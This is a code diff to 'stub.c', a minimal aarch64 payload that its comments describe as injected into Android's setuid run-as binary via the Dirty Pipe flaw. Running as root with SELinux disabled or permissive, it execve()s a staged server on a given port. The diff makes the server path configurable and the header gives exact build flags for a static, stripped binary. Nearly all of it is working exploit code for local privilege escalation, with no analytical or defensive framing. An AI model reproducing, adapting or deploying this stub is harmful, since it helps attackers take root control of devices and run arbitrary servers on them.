@@ -1,7 +1,7 @@
 /* stub.c — tiny (<4KB) aarch64 stub injected into run-as via Dirty Pipe.
  * Runs as euid 0 (run-as is setuid) with SELinux off/permissive.
- * Simply execve()s the staged server at /data/local/tmp/ssrv, passing
- * through argv[1] (the port string) as ssrv's argv[1].
+ * Execve()s the server path (argv[2], or /data/local/tmp/ssrv by default),
+ * passing argv[1] (the port string) as the server's argv[1].
  *
  * Build: zig cc -target aarch64-linux-musl -static -nostdlib -O2 \
  *        -fno-stack-protector -Wl,-e,_start -Wl,--build-id=none -Wl,--strip-all \
@@ -23,18 +23,18 @@ static sint sc(sint n, sint a, sint b, sint c, sint d, sint e) {
 }
 void _start(void) {
   /* aarch64: at process entry, sp -> [argc][argv[0]..argv[n-1]][NULL][envp..] */
-  long sp_argc = *(volatile long *)__builtin_frame_address(0);
-  (void)sp_argc;
   register long sp asm("sp");
   char **argv = (char **)(sp + 8);
-  char *port = argv[1];
+  char *port = argv[1];      /* may be NULL -> server uses default */
+  char *srv = argv[2];       /* may be NULL -> /data/local/tmp/ssrv */
+  static const char dflt[] = "/data/local/tmp/ssrv";
+  if (!srv) srv = (char *)dflt;
 
-  static const char path[] = "/data/local/tmp/ssrv";
   char *newargv[3];
-  newargv[0] = (char *)path;
-  newargv[1] = port; /* may be NULL -> ssrv uses default */
+  newargv[0] = srv;
+  newargv[1] = port;
   newargv[2] = 0;
   char *envp[] = {0};
-  sc(221, (sint)path, (sint)newargv, (sint)envp, 0, 0); /* execve */
+  sc(221, (sint)srv, (sint)newargv, (sint)envp, 0, 0); /* execve */
   sc(93, 127, 0, 0, 0, 0);                             /* exit(127) */
 }
